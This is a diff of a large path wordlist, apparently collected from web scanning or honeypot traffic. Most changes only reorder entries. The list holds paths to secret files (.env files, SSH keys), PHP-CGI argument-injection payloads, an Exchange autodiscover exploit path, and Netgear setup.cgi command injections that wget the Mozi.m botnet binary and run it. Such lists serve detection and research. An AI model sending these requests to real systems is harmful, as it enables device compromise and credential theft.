@@ -298,12 +298,12 @@ server/.git/config
 vendor/phpunit/phpunit/Util/PHP/eval-stdin.php
 wp-config.php~
 .env.sandbox
+actuator/health
 config/database.yml
 configuration/.env
 docker/.env
 sdk
 ?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
-actuator/health
 database/.env
 hello.world?%ADd+allow_url_include%3d1+%ADd+auto_prepend_file%3dphp://input
 index.php?-d+allow_url_include%3don+-d+auto_prepend_file%3dphp%3a//input
@@ -414,6 +414,7 @@ local_settings.py
 RDWeb
 abc6
 abc8
+autodiscover/autodiscover.json?@zdi/Powershell
 backup.zip
 config/config.php
 ecp/Current/exporttool/microsoft.exchange.ediscovery.exporttool.application
@@ -425,7 +426,6 @@ www.zip
 .ssh/id_ed25519
 Gemfile.lock
 abc7
-autodiscover/autodiscover.json?@zdi/Powershell
 composer.json
 composer.lock
 deploy/.env
@@ -675,6 +675,7 @@ admin/modules/framework/amp_conf/var/www/html/admin/config.php
 administrator/
 api/.env.staging
 api/config.env
+app-ads.txt
 app/.env.example
 aws-ses.json
 aws.json
@@ -775,7 +776,6 @@ api/sonicos/tfa
 api/v1/validate/code
 api/v2/cmdb/system/admin
 api/v2/cmdb/system/admin/admin
-app-ads.txt
 app.js
 appliance
 auth
@@ -5195,6 +5195,7 @@ settings.php.bak
 settings.py?v=18e62111c487f877
 settings.tar.gz
 settings.zip
+setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:35486/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:43816/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:47090/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
 setup.cgi?next_file=netgear.cfg&todo=syscmd&cmd=rm_DEFANGED+/tmp/*;wget+http://127.0.0.1:47988/Mozi.m+-O+/tmp/netgear;sh+netgear&curpath=/&currentsetting.htm=1
